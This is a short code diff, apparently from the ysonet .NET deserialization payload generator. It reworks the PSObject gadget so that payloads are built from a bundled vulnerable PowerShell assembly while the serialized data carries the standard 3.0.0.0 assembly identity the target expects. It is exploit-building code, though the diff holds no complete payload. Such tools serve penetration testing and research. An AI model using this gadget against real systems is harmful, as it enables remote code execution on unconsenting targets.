@@ -16,16 +16,20 @@ namespace ysonet.Generators
         }
 
         string _xml;
+        readonly Type _psObjectType;
         public void GetObjectData(SerializationInfo info, StreamingContext context)
         {
-            Assembly asm = Assembly.Load("System.Management.Automation, Version=3.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35");
-            info.SetType(asm.GetType("System.Management.Automation.PSObject"));
-            //info.SetType(typeof(System.Management.Automation.PSObject));
+            // Build with the bundled vulnerable assembly, which is available even when
+            // the generator has no Windows PowerShell installation. The target still
+            // needs the normal 3.0.0.0 identity on the wire, not the bundled 1.3.3.7.
+            info.SetType(_psObjectType);
+            info.AssemblyName = "System.Management.Automation, Version=3.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35";
             info.AddValue("CliXml", _xml);
         }
-        public PsObjectMarshal(string xml)
+        public PsObjectMarshal(string xml, Type psObjectType)
         {
             _xml = xml;
+            _psObjectType = psObjectType;
         }
     }
 
@@ -159,7 +163,8 @@ namespace ysonet.Generators
                 clixml = XmlMinifier.Minify(clixml, null, null, FormatterType.None, true);
             }
 
-            PsObjectMarshal payload = new PsObjectMarshal(clixml);
+            PsObjectMarshal payload = new PsObjectMarshal(clixml,
+                asm.GetType("System.Management.Automation.PSObject", true));
 
             if (inputArgs.Test)
                 serializationBinder = new LocalBinder(); // to use the vulnerable version when testing flag has been set
